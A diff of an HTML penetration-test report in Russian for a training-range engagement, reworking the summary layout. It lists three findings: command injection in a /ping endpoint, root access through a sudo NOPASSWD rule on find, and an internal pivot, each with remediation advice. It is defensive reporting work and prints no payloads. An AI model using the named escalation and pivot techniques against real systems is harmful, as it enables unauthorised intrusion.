-<nav aria-label="Содержание"><ol class="toc-list"><li><a href="#summary" data-toc>1. Краткое резюме</a><ol class="toc-sublist"><li><a href="#objective" data-toc>1.1 Цель</a></li><li><a href="#verdict" data-toc>1.2 Общий риск в бизнес-терминах</a></li><li><a href="#business-issues" data-toc>1.3 Три главных бизнес-проблемы</a></li><li><a href="#fix-first" data-toc>1.4 Что исправить в первую очередь</a></li><li><a href="#exec-coverage" data-toc>1.5 Покрытие и ограничения</a></li><li><a href="#signoff" data-toc>1.6 Согласование</a></li><li><a href="#top-findings" data-toc>1.7 Ключевые находки</a></li></ol></li><li><a href="#scope" data-toc>2. Область работ и авторизация</a></li><li><a href="#methodology" data-toc>3. Методология</a><ol class="toc-sublist"><li><a href="#coverage" data-toc>3.1 Покрытие</a></li></ol></li><li><a href="#risk" data-toc>4. Оценка риска</a><ol class="toc-sublist"><li><a href="#severity-chart" data-toc>4.1 Находки по критичности</a></li><li><a href="#cvss-bands" data-toc>4.2 Диапазоны критичности CVSS v3.1 / NIST</a></li><li><a href="#coverage-summary" data-toc>4.3 Сводка покрытия</a></li><li><a href="#remediation-priority" data-toc>4.4 Приоритет устранения</a></li></ol></li><li><a href="#compliance" data-toc>5. Сопоставление с требованиями</a><ol class="toc-sublist"><li><a href="#owasp-checklist" data-toc>5.1 Чек-лист OWASP Top 10 2021</a></li></ol></li><li><a href="#findings" data-toc>6. Находки</a><ol class="toc-sublist"><li><a href="#findings-register" data-toc>6.1 Реестр находок</a></li><li><a href="#findings-detail" data-toc>6.2 Подробности находок</a></li><li><a href="#remediation" data-toc>6.3 План устранения и повторной проверки</a></li><li><a href="#retest" data-toc>6.4 Повторная проверка и закрытие</a></li></ol></li><li><a href="#evidence" data-toc>7. Реестр доказательств</a></li><li><a href="#tools" data-toc>8. Приложение — перечень инструментов</a></li><li><a href="#disclaimer" data-toc>9. Отказ от ответственности</a></li></ol></nav>
+<nav aria-label="Содержание"><ol class="toc-list"><li><a href="#summary" data-toc>1. Краткое резюме</a></li><li><a href="#scope" data-toc>2. Область работ и авторизация</a></li><li><a href="#methodology" data-toc>3. Методология</a></li><li><a href="#risk" data-toc>4. Оценка риска</a></li><li><a href="#compliance" data-toc>5. Сопоставление с требованиями</a></li><li><a href="#findings" data-toc>6. Находки</a></li><li><a href="#evidence" data-toc>7. Реестр доказательств</a></li><li><a href="#tools" data-toc>8. Приложение — перечень инструментов</a></li><li><a href="#disclaimer" data-toc>9. Отказ от ответственности</a></li></ol></nav>
 </details>
 <div class="toc-actions">
+<button type="button" id="expand-details" data-expand="Раскрыть технические детали" data-collapse="Свернуть технические детали">Раскрыть технические детали</button>
 <button type="button" id="theme-toggle">Сменить тему</button>
 <button type="button" id="print-report">Печать / сохранить в PDF</button>
 </div>
 </div>
 </aside>
 <main id="main" class="report-body">
-<div class="brand-bar"><span class="brand-name">[COMPANY NAME]</span><span class="brand-meta"><span>КОНФИДЕНЦИАЛЬНО</span><span>Версия отчёта: [REPORT VERSION]</span><span>Идентификатор отчёта: [REPORT ID]</span></span></div>
+<div class="brand-bar"><span class="brand-name">DSH Red Team</span><span class="brand-meta"><span>КОНФИДЕНЦИАЛЬНО</span><span>Версия отчёта: 1.0</span><span>Идентификатор отчёта: RT-20261127-F11C</span></span></div>
 <section id="summary" class="report-section major">
 <h2>Краткое резюме</h2>
 <p class="lede">Настоящий отчёт охватывает проект DEFAULT mode — exploit/privesc/lateral/post для Local training range. Работы выполнялись с 2026-11-27 по 2026-11-27 в режиме «Стандартный» в отношении 1 авторизованных записей области работ. Отчёт сформирован исключительно из зафиксированного состояния проекта.</p>
-<h3 id="objective">Цель</h3>
-<ul><li>Prove exploitation, privilege escalation, lateral movement and post-exploitation end-to-end</li></ul>
-<h3 id="verdict">Общий риск в бизнес-терминах</h3>
-<p class="lede">Требуются немедленные действия. Подтверждённые эксплуатируемые слабости могут привести к утечке данных клиентов, компрометации учётных записей или нарушению работы бизнеса.</p>
-<h3 id="business-issues">Три главных бизнес-проблемы</h3>
-<div class="exec-grid"><article class="exec-card sev-critical">
-<h4>F-01 — OS command injection in /ping?host= (unauthenticated RCE)</h4>
-<div class="badges"><span class="badge sev-critical"><span class="sev-dot" aria-hidden="true"></span>Критическая</span><span class="badge">CVSS 9.8</span></div>
-<p><strong>Влияние на бизнес:</strong> Не зафиксировано</p>
-</article><article class="exec-card sev-high">
-<h4>F-02 — Sudo misconfiguration: NOPASSWD /usr/bin/find enables root (GTFOBins)</h4>
-<div class="badges"><span class="badge sev-high"><span class="sev-dot" aria-hidden="true"></span>Высокая</span><span class="badge">CVSS 7.8</span></div>
-<p><strong>Влияние на бизнес:</strong> Не зафиксировано</p>
-</article><article class="exec-card sev-medium">
-<h4>F-03 — Internal service exposure via command-injection pivot to internal:8080</h4>
-<div class="badges"><span class="badge sev-medium"><span class="sev-dot" aria-hidden="true"></span>Средняя</span><span class="badge">CVSS 4.9</span></div>
-<p><strong>Влияние на бизнес:</strong> Не зафиксировано</p>
-</article></div>
-<h3 id="fix-first">Что исправить в первую очередь</h3>
-<ol class="fix-first"><li>F-01 — OS command injection in /ping?host= (unauthenticated RCE): Never interpolate user input into a shell. Use an allow-list of hosts and a direct exec of the ping binary with argument arrays (no shell=True), or better an in-process ICMP/TCP check. Add authn/authz on the endpoint, disable the diagnostic in production, and log/alert on metacharacters. (рекомендуемый срок: 24 часа)</li><li>F-02 — Sudo misconfiguration: NOPASSWD /usr/bin/find enables root (GTFOBins): Remove the NOPASSWD find rule. Never allow interpreters or tools with -exec/editor escapes in sudoers; if a diagnostic is required, grant a tight wrapper script with fixed arguments. Enforce Cmnd_Alias allow-lists, log sudo, and monitor for GTFOBins patterns. (рекомендуемый срок: 7 дней)</li><li>F-03 — Internal service exposure via command-injection pivot to internal:8080: Segment the lab/production network so DMZ entry hosts cannot initiate arbitrary connections to internal management/service networks (deny by default egress, explicit allow-lists). Require authentication on internal services, prefer mTLS, and remove diagnostic command execution endpoints entirely so a web compromise is not a network pivot. (рекомендуемый срок: 30 дней)</li></ol>
-<h3 id="exec-coverage">Покрытие и ограничения</h3>
-<p>Этапов завершено: 9 из 9 (100%). Проверок WSTG: 3. Находок с доказательствами: 3 из 3 (100%).</p>
-<p class="tag">Ограничения для этого проекта не зафиксированы.</p>
-<div class="signoff" id="signoff"><h3>Согласование</h3><p>Подготовил: [PREPARED BY] · Проверил: [REVIEWED BY] · Согласование заказчика: [CLIENT SIGN-OFF]</p></div>
-<div class="dashboard">
-<section class="risk-card" aria-label="Индекс риска (0–100)">
-<p class="kicker">Индекс риска (0–100)</p>
-<p class="risk-value">48<span>/100</span></p>
-<div class="risk-meter" role="img" aria-label="Индекс риска (0–100): 48 / 100"><span style="width:48%"></span></div>
-<p class="risk-posture">Критическая</p>
-<p class="risk-note">Индекс риска — вспомогательная сумма баллов: критическая находка — 25, высокая — 15, средняя — 8, низкая — 3, информационная — 1, но не более 100. Он рассчитан по зафиксированным находкам и не является оценкой CVSS.</p>
+<p class="objective" id="objective"><span class="k">Цель</span> Prove exploitation, privilege escalation, lateral movement and post-exploitation end-to-end</p>
+<section class="verdict-panel" id="verdict" aria-label="Общий риск в бизнес-терминах">
+<p class="kicker">Общий риск в бизнес-терминах</p>
+<div class="verdict-head"><span class="verdict-posture sev-critical">Критическая</span><span class="verdict-index">Индекс риска (0–100): 48 / 100</span></div>
+<p class="verdict-text">Требуются немедленные действия. Подтверждённые эксплуатируемые слабости могут привести к утечке данных клиентов, компрометации учётных записей или нарушению работы бизнеса.</p>
+<div class="severity-mix" role="img" aria-label="Распределение критичности"><span class="segment sev-critical" style="width:33.3%" title="Критическая: 1"><span class="sr-only">Критическая: 1</span></span><span class="segment sev-high" style="width:33.3%" title="Высокая: 1"><span class="sr-only">Высокая: 1</span></span><span class="segment sev-medium" style="width:33.3%" title="Средняя: 1"><span class="sr-only">Средняя: 1</span></span><span class="segment sev-low" style="width:0%" title="Низкая: 0"><span class="sr-only">Низкая: 0</span></span><span class="segment sev-info" style="width:0%" title="Информационная: 0"><span class="sr-only">Информационная: 0</span></span></div>
+<p class="severity-caption">1 критическая · 1 высокая · 1 средняя</p>
+<p class="verdict-note">Индекс риска — вспомогательная сумма баллов: критическая находка — 25, высокая — 15, средняя — 8, низкая — 3, информационная — 1, но не более 100. Он рассчитан по зафиксированным находкам и не является оценкой CVSS.</p>
 </section>
-<div class="tiles"><div class="kpi"><span class="kpi-label">Находки</span><strong class="kpi-value">3</strong></div><div class="kpi tone-ok"><span class="kpi-label">Проверено</span><strong class="kpi-value">3</strong></div><div class="kpi tone-critical"><span class="kpi-label">Эксплуатировано</span><strong class="kpi-value">0</strong></div><div class="kpi"><span class="kpi-label">Средний CVSS</span><strong class="kpi-value">7.5</strong></div><div class="kpi"><span class="kpi-label">Записей доказательств</span><strong class="kpi-value">10</strong></div></div>
-<div class="dashboard-panel severity-panel">
-<h3>Распределение критичности</h3>
-<div class="severity-bar" role="img" aria-label="Распределение критичности"><span class="segment sev-critical" style="width:33.3%" title="Критическая: 1"><span class="sr-only">Критическая: 1</span></span><span class="segment sev-high" style="width:33.3%" title="Высокая: 1"><span class="sr-only">Высокая: 1</span></span><span class="segment sev-medium" style="width:33.3%" title="Средняя: 1"><span class="sr-only">Средняя: 1</span></span><span class="segment sev-low" style="width:0%" title="Низкая: 0"><span class="sr-only">Низкая: 0</span></span><span class="segment sev-info" style="width:0%" title="Информационная: 0"><span class="sr-only">Информационная: 0</span></span></div>
-<div class="severity-tiles"><div class="sev-tile sev-critical"><span class="sev-tile-label">Критическая</span><strong>1</strong><span class="tag">33%</span></div><div class="sev-tile sev-high"><span class="sev-tile-label">Высокая</span><strong>1</strong><span class="tag">33%</span></div><div class="sev-tile sev-medium"><span class="sev-tile-label">Средняя</span><strong>1</strong><span class="tag">33%</span></div><div class="sev-tile sev-low"><span class="sev-tile-label">Низкая</span><strong>0</strong><span class="tag">0%</span></div><div class="sev-tile sev-info"><span class="sev-tile-label">Информационная</span><strong>0</strong><span class="tag">0%</span></div></div>
-</div>
-<div class="dashboard-panel coverage-panel">
-<h3>Покрытие и доказательства</h3>
+<section class="brief-block">
+<h3 id="business-issues">Три главных бизнес-проблемы</h3>
+<ol class="issue-list"><li class="issue issue-critical">
+<div class="issue-head"><span class="issue-rank" aria-hidden="true">1</span>
+<div class="issue-title"><a href="#finding-F-01">F-01 — OS command injection in /ping?host= (unauthenticated RCE)</a>
+<span class="issue-meta">Критическая · CVSS 9.8 · http://192.168.100.101:8081/ping</span></div></div>
+<p class="issue-impact"><span class="k">Влияние на бизнес:</span> Не зафиксировано</p>
+</li><li class="issue issue-high">
+<div class="issue-head"><span class="issue-rank" aria-hidden="true">2</span>
+<div class="issue-title"><a href="#finding-F-02">F-02 — Sudo misconfiguration: NOPASSWD /usr/bin/find enables root (GTFOBins)</a>
+<span class="issue-meta">Высокая · CVSS 7.8 · host entry (192.168.100.101)</span></div></div>
+<p class="issue-impact"><span class="k">Влияние на бизнес:</span> Не зафиксировано</p>
+</li><li class="issue issue-medium">
+<div class="issue-head"><span class="issue-rank" aria-hidden="true">3</span>
+<div class="issue-title"><a href="#finding-F-03">F-03 — Internal service exposure via command-injection pivot to internal:8080</a>
+<span class="issue-meta">Средняя · CVSS 4.9 · http://192.168.100.101:8081/ping (pivot host entry)</span></div></div>
+<p class="issue-impact"><span class="k">Влияние на бизнес:</span> Не зафиксировано</p>
+</li></ol>
+</section>
+<section class="brief-block">
+<h3 id="fix-first">Что исправить в первую очередь</h3>
+<ol class="fix-list"><li>
+<span class="fix-when">24 часа</span>
+<div class="fix-body"><a href="#finding-F-01"><strong>F-01 — OS command injection in /ping?host= (unauthenticated RCE)</strong></a><p>Never interpolate user input into a shell. Use an allow-list of hosts and a direct exec of the ping binary with argument arrays (no shell=True), or better an in-process ICMP/TCP check. Add authn/authz on the endpoint, d…</p></div>
+</li><li>
+<span class="fix-when">7 дней</span>
+<div class="fix-body"><a href="#finding-F-02"><strong>F-02 — Sudo misconfiguration: NOPASSWD /usr/bin/find enables root (GTFOBins)</strong></a><p>Remove the NOPASSWD find rule. Never allow interpreters or tools with -exec/editor escapes in sudoers; if a diagnostic is required, grant a tight wrapper script with fixed arguments. Enforce Cmnd_Alias allow-lists, log …</p></div>
+</li><li>
+<span class="fix-when">30 дней</span>
+<div class="fix-body"><a href="#finding-F-03"><strong>F-03 — Internal service exposure via command-injection pivot to internal:8080</strong></a><p>Segment the lab/production network so DMZ entry hosts cannot initiate arbitrary connections to internal management/service networks (deny by default egress, explicit allow-lists). Require authentication on internal serv…</p></div>
+</li></ol>
+</section>
+<section class="brief-block" id="exec-coverage">
+<h3>Покрытие и ограничения</h3>
+<div class="coverage-matrix">
 <div class="coverage-row">
-<span class="coverage-label">Фаз завершено</span>
+<span class="coverage-label">Фаз учтено</span>
 <span class="coverage-value">9 из 9 · 100%</span>
-<span class="bar" role="img" aria-label="Фаз завершено: 9 из 9 · 100%"><span style="width:100%"></span></span></div>
+<span class="bar" role="img" aria-label="Фаз учтено: 9 из 9 · 100%"><span style="width:100%"></span></span></div>
 <div class="coverage-row">
 <span class="coverage-label">Проверок WSTG</span>
 <span class="coverage-value">3 · 3%</span>
 <span class="bar" role="img" aria-label="Проверок WSTG: 3 · 3%"><span style="width:3%"></span></span></div>
 <div class="coverage-row">
-<span class="coverage-label">Находок с доказательствами</span>
+<span class="coverage-label">Обеспеченность доказательствами</span>
 <span class="coverage-value">3 из 3 · 100%</span>
-<span class="bar" role="img" aria-label="Находок с доказательствами: 3 из 3 · 100%"><span style="width:100%"></span></span></div>
-<p class="tag">записей: 10 · 10 KB</p>
+<span class="bar" role="img" aria-label="Обеспеченность доказательствами: 3 из 3 · 100%"><span style="width:100%"></span></span></div>
 </div>
-<div class="dashboard-panel attack-panel">
-<h3>Зафиксированный путь атаки</h3>
-<ol class="attack-path"><li><a href="#finding-nd_mwyze8zm0faaxk">F-01 — OS command injection in /ping?host= (unauthenticated RCE)</a> <span class="tag">http://192.168.100.101:8081/ping</span></li><li><a href="#finding-nd_mwyzfk7s06tu9p">F-02 — Sudo misconfiguration: NOPASSWD /usr/bin/find enables root (GTFOBins)</a> <span class="tag">host entry (192.168.100.101)</span></li><li><a href="#finding-nd_mwyzg3be176uvu">F-03 — Internal service exposure via command-injection pivot to internal:8080</a> <span class="tag">http://192.168.100.101:8081/ping (pivot host entry)</span></li></ol>
-</div>
-</div>
-<div class="prose">
-<p>Зафиксировано находок: 3, в том числе критических — 1, высоких — 1, средних — 1, низких — 0, информационных — 0.</p>
-<p>Совокупная оценка риска — Критическая. Средняя оценка CVSS: 7.5. Находок с подтверждённой эксплуатацией: 0.</p>
-<p>Хранилище доказательств: записей — 10, общий размер — 10 KB.</p>
-</div>
-<h3 id="top-findings">Ключевые находки</h3>
-<p>Ниже перечислены пять наиболее значимых находок; подробности приведены в разделе находок.</p>
-<div class="table-wrap" role="region" aria-label="Ключевые находки" tabindex="0"><table class="data-table findings-register"><caption>Ключевые находки</caption><thead><tr><th scope="col">#</th><th scope="col">Идентификатор</th><th scope="col">Название</th><th scope="col">Критичность</th><th scope="col">Оценка CVSS</th><th scope="col">Актив</th></tr></thead><tbody><tr><td data-label="#">1</td><td data-label="Идентификатор">F-01</td><td data-label="Название">OS command injection in /ping?host= (unauthenticated RCE)</td><td data-label="Критичность"><span class="badge sev-critical"><span class="sev-dot" aria-hidden="true"></span>Критическая</span></td><td data-label="Оценка CVSS">9.8</td><td data-label="Актив">http://192.168.100.101:8081/ping</td></tr><tr><td data-label="#">2</td><td data-label="Идентификатор">F-02</td><td data-label="Название">Sudo misconfiguration: NOPASSWD /usr/bin/find enables root (GTFOBins)</td><td data-label="Критичность"><span class="badge sev-high"><span class="sev-dot" aria-hidden="true"></span>Высокая</span></td><td data-label="Оценка CVSS">7.8</td><td data-label="Актив">host entry (192.168.100.101)</td></tr><tr><td data-label="#">3</td><td data-label="Идентификатор">F-03</td><td data-label="Название">Internal service exposure via command-injection pivot to internal:8080</td><td data-label="Критичность"><span class="badge sev-medium"><span class="sev-dot" aria-hidden="true"></span>Средняя</span></td><td data-label="Оценка CVSS">4.9</td><td data-label="Актив">http://192.168.100.101:8081/ping (pivot host entry)</td></tr></tbody></table></div>
-
+<dl class="fact-list">
+<div><dt>Авторизованных записей</dt><dd>1</dd></div>
+<div><dt>Записи доказательств</dt><dd>10 · 10 KB</dd></div>
+</dl>
+<p class="tag">Хранилище доказательств: записей — 10, общий размер — 10 KB.</p>
+<p class="tag">Ограничения для этого проекта не зафиксированы.</p>
+</section>
+<div class="signoff" id="signoff"><h3>Согласование</h3><p>Подготовил: DSH Red Team · Проверил: Independent QA review · Согласование заказчика: Local training range authorized representative</p></div><p class="brief-next no-print"><a href="#findings">Находки →</a></p>
 </section>
 <section id="scope" class="report-section major">
 <h2>Область работ и авторизация</h2>
@@ -569,9 +610,11 @@ button.copy:hover{border-color:var(--accent)}
 </div>
 
 </section>
-<section id="methodology" class="report-section major">
+<section id="methodology" class="report-section major is-secondary">
 <h2>Методология</h2>
-<p>Работы выполнялись по фазам PTES. Статус и длительность фаз рассчитаны по зафиксированным отметкам времени; оценочные значения не приводятся.</p><p class="tag">Структура: фазы PTES, уровни и метрики вектора CVSS v3.1, OWASP Top 10 2021, OWASP WSTG и идентификаторы CWE. Контроли PCI DSS v4.0 и ISO/IEC 27001:2022 приводятся только при наличии меток на находке.</p>
+<details class="section-details">
+<summary><span>Показать вспомогательный анализ</span><span class="details-hint"></span></summary>
+<div class="section-body"><p>Работы выполнялись по фазам PTES. Статус и длительность фаз рассчитаны по зафиксированным отметкам времени; оценочные значения не приводятся.</p><p class="tag">Структура: фазы PTES, уровни и метрики вектора CVSS v3.1, OWASP Top 10 2021, OWASP WSTG и идентификаторы CWE. Контроли PCI DSS v4.0 и ISO/IEC 27001:2022 приводятся только при наличии меток на находке.</p>
 
 <h3 id="coverage">Покрытие</h3><p>Общее покрытие WSTG: 3%.</p>
 <p>Покрытие по фазам:</p><div class="coverage-matrix"><div class="coverage-row">
@@ -633,30 +676,36 @@ button.copy:hover{border-color:var(--accent)}
 <span class="coverage-label">A10 Подделка запросов на стороне сервера (SSRF)</span>
 <span class="coverage-value">0%</span>
 <span class="bar" role="img" aria-label="A10 Подделка запросов на стороне сервера (SSRF): 0%"><span style="width:0%"></span></span></div></div>
-<p>Проверенные проверки WSTG: WSTG-ATHN-02, WSTG-CONF-01, WSTG-INPV-12.</p><ul class="chip-list"><li><code>WSTG-ATHN-02</code></li><li><code>WSTG-CONF-01</code></li><li><code>WSTG-INPV-12</code></li></ul>
+<p>Проверенные проверки WSTG: WSTG-ATHN-02, WSTG-CONF-01, WSTG-INPV-12.</p><ul class="chip-list"><li><code>WSTG-ATHN-02</code></li><li><code>WSTG-CONF-01</code></li><li><code>WSTG-INPV-12</code></li></ul></div>
+</details>
 </section>
-<section id="risk" class="report-section major">
+<section id="risk" class="report-section major is-secondary">
 <h2>Оценка риска</h2>
-<p>Распределение находок по уровням критичности. Используются диапазоны CVSS v3.1.</p>
+<details class="section-details">
+<summary><span>Показать вспомогательный анализ</span><span class="details-hint"></span></summary>
+<div class="section-body"><p>Распределение находок по уровням критичности. Используются диапазоны CVSS v3.1.</p>
 <dl class="meta-grid"><div><dt>Индекс риска</dt><dd>48 / 100</dd></div><div><dt>Максимальный CVSS</dt><dd>9.8</dd></div><div><dt>Средняя оценка CVSS</dt><dd>7.5</dd></div></dl>
 <h3 id="severity-chart">Находки по критичности</h3>
 <p class="tag">Количество и доля от всех зафиксированных находок. Длина полос масштабирована по максимальной категории.</p>
-<div class="table-wrap" role="region" aria-label="Находки по критичности" tabindex="0"><table class="data-table risk-table"><caption>Находки по критичности</caption><thead><tr><th scope="col">Критичность</th><th scope="col">Оценка CVSS</th><th scope="col">Количество</th><th scope="col">Доля</th><th scope="col">Распределение</th><th scope="col">Находки</th></tr></thead><tbody><tr><td data-label="Критичность"><span class="badge sev-critical"><span class="sev-dot" aria-hidden="true"></span>Критическая</span></td><td data-label="Оценка CVSS">9.0 – 10.0</td><td data-label="Количество">1</td><td data-label="Доля">33.3%</td><td data-label="Распределение"><span class="data-bar sev-critical" role="img" aria-label="33.3%"><span style="width:33.3%"></span></span></td><td data-label="Находки">nd_mwyze8zm0faaxk</td></tr><tr><td data-label="Критичность"><span class="badge sev-high"><span class="sev-dot" aria-hidden="true"></span>Высокая</span></td><td data-label="Оценка CVSS">7.0 – 8.9</td><td data-label="Количество">1</td><td data-label="Доля">33.3%</td><td data-label="Распределение"><span class="data-bar sev-high" role="img" aria-label="33.3%"><span style="width:33.3%"></span></span></td><td data-label="Находки">nd_mwyzfk7s06tu9p</td></tr><tr><td data-label="Критичность"><span class="badge sev-medium"><span class="sev-dot" aria-hidden="true"></span>Средняя</span></td><td data-label="Оценка CVSS">4.0 – 6.9</td><td data-label="Количество">1</td><td data-label="Доля">33.3%</td><td data-label="Распределение"><span class="data-bar sev-medium" role="img" aria-label="33.3%"><span style="width:33.3%"></span></span></td><td data-label="Находки">nd_mwyzg3be176uvu</td></tr><tr><td data-label="Критичность"><span class="badge sev-low"><span class="sev-dot" aria-hidden="true"></span>Низкая</span></td><td data-label="Оценка CVSS">0.1 – 3.9</td><td data-label="Количество">0</td><td data-label="Доля">0%</td><td data-label="Распределение"><span class="data-bar sev-low" role="img" aria-label="0%"><span style="width:0%"></span></span></td><td data-label="Находки">Нет</td></tr><tr><td data-label="Критичность"><span class="badge sev-info"><span class="sev-dot" aria-hidden="true"></span>Информационная</span></td><td data-label="Оценка CVSS">0.0</td><td data-label="Количество">0</td><td data-label="Доля">0%</td><td data-label="Распределение"><span class="data-bar sev-info" role="img" aria-label="0%"><span style="width:0%"></span></span></td><td data-label="Находки">Нет</td></tr></tbody></table></div>
+<div class="table-wrap" role="region" aria-label="Находки по критичности" tabindex="0"><table class="data-table risk-table"><caption>Находки по критичности</caption><thead><tr><th scope="col">Критичность</th><th scope="col">Оценка CVSS</th><th scope="col">Количество</th><th scope="col">Доля</th><th scope="col">Распределение</th><th scope="col">Находки</th></tr></thead><tbody><tr><td data-label="Критичность"><span class="badge sev-critical"><span class="sev-dot" aria-hidden="true"></span>Критическая</span></td><td data-label="Оценка CVSS">9.0 – 10.0</td><td data-label="Количество">1</td><td data-label="Доля">33.3%</td><td data-label="Распределение"><span class="data-bar sev-critical" role="img" aria-label="33.3%"><span style="width:33.3%"></span></span></td><td data-label="Находки">F-01</td></tr><tr><td data-label="Критичность"><span class="badge sev-high"><span class="sev-dot" aria-hidden="true"></span>Высокая</span></td><td data-label="Оценка CVSS">7.0 – 8.9</td><td data-label="Количество">1</td><td data-label="Доля">33.3%</td><td data-label="Распределение"><span class="data-bar sev-high" role="img" aria-label="33.3%"><span style="width:33.3%"></span></span></td><td data-label="Находки">F-02</td></tr><tr><td data-label="Критичность"><span class="badge sev-medium"><span class="sev-dot" aria-hidden="true"></span>Средняя</span></td><td data-label="Оценка CVSS">4.0 – 6.9</td><td data-label="Количество">1</td><td data-label="Доля">33.3%</td><td data-label="Распределение"><span class="data-bar sev-medium" role="img" aria-label="33.3%"><span style="width:33.3%"></span></span></td><td data-label="Находки">F-03</td></tr><tr><td data-label="Критичность"><span class="badge sev-low"><span class="sev-dot" aria-hidden="true"></span>Низкая</span></td><td data-label="Оценка CVSS">0.1 – 3.9</td><td data-label="Количество">0</td><td data-label="Доля">0%</td><td data-label="Распределение"><span class="data-bar sev-low" role="img" aria-label="0%"><span style="width:0%"></span></span></td><td data-label="Находки">Нет</td></tr><tr><td data-label="Критичность"><span class="badge sev-info"><span class="sev-dot" aria-hidden="true"></span>Информационная</span></td><td data-label="Оценка CVSS">0.0</td><td data-label="Количество">0</td><td data-label="Доля">0%</td><td data-label="Распределение"><span class="data-bar sev-info" role="img" aria-label="0%"><span style="width:0%"></span></span></td><td data-label="Находки">Нет</td></tr></tbody></table></div>
 <h3 id="cvss-bands">Диапазоны критичности CVSS v3.1 / NIST</h3>
 <p class="tag">Количество в диапазонах считается по зафиксированным базовым оценкам CVSS v3.1. Находки без оценки учитываются отдельно и не относятся ни к одному диапазону.</p>
 <div class="table-wrap" role="region" aria-label="Диапазоны критичности CVSS v3.1 / NIST" tabindex="0"><table class="data-table cvss-table"><caption>Диапазоны критичности CVSS v3.1 / NIST</caption><thead><tr><th scope="col">Диапазон</th><th scope="col">Значения CVSS</th><th scope="col">Находки</th><th scope="col">Доля</th><th scope="col">Распределение</th></tr></thead><tbody><tr><td data-label="Диапазон">Нет</td><td data-label="Значения CVSS">0.0</td><td data-label="Находки">0</td><td data-label="Доля">0%</td><td data-label="Распределение"><span class="data-bar sev-info" role="img" aria-label="0%"><span style="width:0%"></span></span></td></tr><tr><td data-label="Диапазон">Низкая</td><td data-label="Значения CVSS">0.1 – 3.9</td><td data-label="Находки">0</td><td data-label="Доля">0%</td><td data-label="Распределение"><span class="data-bar sev-low" role="img" aria-label="0%"><span style="width:0%"></span></span></td></tr><tr><td data-label="Диапазон">Средняя</td><td data-label="Значения CVSS">4.0 – 6.9</td><td data-label="Находки">1</td><td data-label="Доля">33.3%</td><td data-label="Распределение"><span class="data-bar sev-medium" role="img" aria-label="33.3%"><span style="width:33.3%"></span></span></td></tr><tr><td data-label="Диапазон">Высокая</td><td data-label="Значения CVSS">7.0 – 8.9</td><td data-label="Находки">1</td><td data-label="Доля">33.3%</td><td data-label="Распределение"><span class="data-bar sev-high" role="img" aria-label="33.3%"><span style="width:33.3%"></span></span></td></tr><tr><td data-label="Диапазон">Критическая</td><td data-label="Значения CVSS">9.0 – 10.0</td><td data-label="Находки">1</td><td data-label="Доля">33.3%</td><td data-label="Распределение"><span class="data-bar sev-critical" role="img" aria-label="33.3%"><span style="width:33.3%"></span></span></td></tr></tbody></table></div>
 <p class="tag">Всего: 3. Оценка CVSS не зафиксирована: 0.</p>
 <h3 id="coverage-summary">Сводка покрытия</h3>
-<div class="table-wrap" role="region" aria-label="Сводка покрытия" tabindex="0"><table class="data-table coverage-table"><caption>Сводка покрытия</caption><thead><tr><th scope="col">Показатель</th><th scope="col">Значение</th></tr></thead><tbody><tr><td data-label="Показатель">Этапы завершены</td><td data-label="Значение">9 из 9 (100%)</td></tr><tr><td data-label="Показатель">Проверки WSTG</td><td data-label="Значение">3 · 3%</td></tr><tr><td data-label="Показатель">Находки с доказательствами</td><td data-label="Значение">3 из 3 находок</td></tr><tr><td data-label="Показатель">Записи доказательств</td><td data-label="Значение">10</td></tr></tbody></table></div>
+<div class="table-wrap" role="region" aria-label="Сводка покрытия" tabindex="0"><table class="data-table coverage-table"><caption>Сводка покрытия</caption><thead><tr><th scope="col">Показатель</th><th scope="col">Значение</th></tr></thead><tbody><tr><td data-label="Показатель">Этапов учтено</td><td data-label="Значение">9 из 9 (100%)</td></tr><tr><td data-label="Показатель">Проверки WSTG</td><td data-label="Значение">3 · 3%</td></tr><tr><td data-label="Показатель">Находки с доказательствами</td><td data-label="Значение">3 из 3 находок</td></tr><tr><td data-label="Показатель">Записи доказательств</td><td data-label="Значение">10</td></tr></tbody></table></div>
 <h3 id="remediation-priority">Приоритет устранения</h3>
 <div class="table-wrap" role="region" aria-label="Приоритет устранения" tabindex="0"><table class="data-table priority-table"><caption>Приоритет устранения</caption><thead><tr><th scope="col">Приоритет</th><th scope="col">Находки</th></tr></thead><tbody><tr><td data-label="Приоритет">P1</td><td data-label="Находки">2</td></tr><tr><td data-label="Приоритет">P2</td><td data-label="Находки">1</td></tr><tr><td data-label="Приоритет">P3</td><td data-label="Находки">0</td></tr><tr><td data-label="Приоритет">P4</td><td data-label="Находки">0</td></tr></tbody></table></div>
 <p class="tag">Приоритеты являются рекомендуемыми ориентирами, рассчитанными по зафиксированной критичности, а не согласованными SLA.</p>
 <p>Средняя оценка CVSS: 7.5. Выявлено активов: 0.</p>
-<h3>Воздействие на бизнес</h3><p>Воздействие приводится только там, где оно зафиксировано оператором; уровни критичности соответствуют CVSS v3.1. Критические и высокие находки устраняются первыми, поскольку они наиболее вероятно влияют на конфиденциальность, целостность или доступность активов в области работ.</p>
+<h3>Воздействие на бизнес</h3><p>Воздействие приводится только там, где оно зафиксировано оператором; уровни критичности соответствуют CVSS v3.1. Критические и высокие находки устраняются первыми, поскольку они наиболее вероятно влияют на конфиденциальность, целостность или доступность активов в области работ.</p></div>
+</details>
 </section>
-<section id="compliance" class="report-section major">
+<section id="compliance" class="report-section major is-secondary">
 <h2>Сопоставление с требованиями</h2>
-<p>Распределение зафиксированных находок по категориям OWASP Top 10 2021.</p>
+<details class="section-details">
+<summary><span>Показать вспомогательный анализ</span><span class="details-hint"></span></summary>
+<div class="section-body"><p>Распределение зафиксированных находок по категориям OWASP Top 10 2021.</p>
 <h3 id="owasp-checklist">Чек-лист OWASP Top 10 2021</h3>
 <p class="tag">Статус выводится только из зафиксированного покрытия и меток находок. Категория помечается как неприменимая только при наличии таких данных в проекте.</p>
